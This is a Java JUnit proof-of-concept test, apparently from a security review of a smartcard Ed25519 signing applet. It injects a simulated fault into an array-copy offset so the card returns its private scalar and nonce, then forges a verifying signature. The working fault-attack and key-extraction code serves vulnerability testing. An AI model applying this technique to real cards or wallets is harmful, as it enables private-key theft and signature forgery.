@@ -1,0 +1,95 @@
+// SPDX-FileCopyrightText: 2026 QuantX
+// SPDX-License-Identifier: AGPL-3.0-or-later
+package org.qntx.card.review5;
+
+import static org.junit.jupiter.api.Assertions.assertEquals;
+
+import java.math.BigInteger;
+import java.util.Map;
+import org.junit.jupiter.api.Test;
+import org.qntx.card.sim.Agent;
+import org.qntx.card.sim.Fault;
+
+/**
+ * Review5 PoC: zeroing the source offset of SIGN_ED25519 begin's response copy returns the stream
+ * slot's first 64 bytes — the Ed25519 scalar a and nonce r — instead of R.
+ */
+final class Ed25519BeginOffsetTest {
+
+    @Test
+    void zeroSourceOffsetReleasesTheEd25519Scalar() throws Exception {
+        for (String semantics : new String[] {"copy", "read"}) {
+            Poc5.ChildOut r = Poc5.child(Ed25519BeginOffsetTest.class, ";ext", semantics);
+            Poc5.saveEvidence(getClass().getSimpleName() + "-" + semantics, r.out());
+            Map<String, String> v = r.values();
+            assertEquals(0, r.exit(), r.out());
+            assertEquals("9000", v.get("SW"), r.out());
+            assertEquals("true", v.get("SCALAR_EQ_HOST"), r.out());
+            assertEquals("true", v.get("SCALAR_PUB_MATCHES"), r.out());
+            assertEquals("true", v.get("FORGE_BC_VERIFIES"), r.out());
+        }
+    }
+
+    public static void main(String[] args) {
+        Poc5.Site site =
+                Poc5.argSite(
+                        "org.qntx.card.Ed25519",
+                        "begin",
+                        "javacard/framework/Util",
+                        "arrayCopy",
+                        2,
+                        1);
+        System.out.println("SITE_WEAVING=" + Agent.siteWeaving());
+        System.out.println("ARG_SITE=" + site.key());
+        System.out.println("ARG_TARGET=" + site.target());
+        System.out.println("FLIP80_SUPPORTED=false");
+
+        Ca5 ca = Ca5.generate();
+        Session5 card = PublicTree5.provisioned(ca, "MAIN");
+        Session5.R5 honest = card.publicKey(1, SecretLeak5.ED_ACCOUNT);
+        H5.Node hostLeaf = H5.slip10Derive(PublicTree5.SEED, SecretLeak5.ED_ACCOUNT);
+        BigInteger hostScalar = H5.ed25519Scalar(hostLeaf.k()).mod(H5.L);
+        byte[] honestEnc = SecretLeak5.edPublicEncFromWei(honest.data());
+        System.out.println("CONTROL_SW=" + PublicTree5.sw(honest.sw()));
+        System.out.println(
+                "CONTROL_EQ_HOST="
+                        + SecretLeak5.eq(honest.data(), H5.ed25519PublicWei(hostLeaf.k())));
+
+        Fault.reset();
+        Fault.armSite(site.key(), 1, Fault.SITE_ZERO);
+        Session5.R5 out = card.beginEd25519(SecretLeak5.ED_ACCOUNT);
+        Fault.reset();
+        byte[] scalarBytes = SecretLeak5.slice(out.data(), 0, 32);
+        BigInteger leakedScalar = scalarBytes == null ? null : H5.big(scalarBytes);
+        byte[] leakedPub =
+                leakedScalar == null ? null : H5.weiEncode(H5.weiMul(leakedScalar, H5.GW));
+        System.out.println("SW=" + PublicTree5.sw(out.sw()));
+        System.out.println("OUT_LEN=" + (out.data() == null ? -1 : out.data().length));
+        System.out.println("SCALAR_EQ_HOST=" + hostScalar.equals(leakedScalar));
+        System.out.println("SCALAR_PUB_MATCHES=" + SecretLeak5.eq(leakedPub, honest.data()));
+        byte[] nonce = SecretLeak5.slice(out.data(), 32, 32);
+        System.out.println("NONCE_PRESENT=" + (nonce != null));
+        byte[] forgery =
+                leakedScalar == null
+                        ? null
+                        : SecretLeak5.edForgeFromScalar(
+                                leakedScalar, honestEnc, SecretLeak5.MESSAGE);
+        boolean verifies =
+                forgery != null && SecretLeak5.bcEdVerify(honestEnc, SecretLeak5.MESSAGE, forgery);
+        System.out.println("FORGE_BC_VERIFIES=" + verifies);
+
+        for (int mode : new int[] {Fault.SITE_ZERO, Fault.SITE_ONES, Fault.SITE_FLIP}) {
+            String label = SecretLeak5.modeLabel(mode);
+            Session5 probe = PublicTree5.provisioned(ca, label);
+            Fault.reset();
+            Fault.armSite(site.key(), 1, mode);
+            Session5.R5 m = probe.beginEd25519(SecretLeak5.ED_ACCOUNT);
+            Fault.reset();
+            boolean leaks =
+                    SecretLeak5.slice(m.data(), 0, 32) != null
+                            && hostScalar.equals(H5.big(SecretLeak5.slice(m.data(), 0, 32)));
+            System.out.println("MODE_" + label + "_SW=" + PublicTree5.sw(m.sw()));
+            System.out.println("MODE_" + label + "_LEAKS_SCALAR=" + leaks);
+        }
+    }
+}
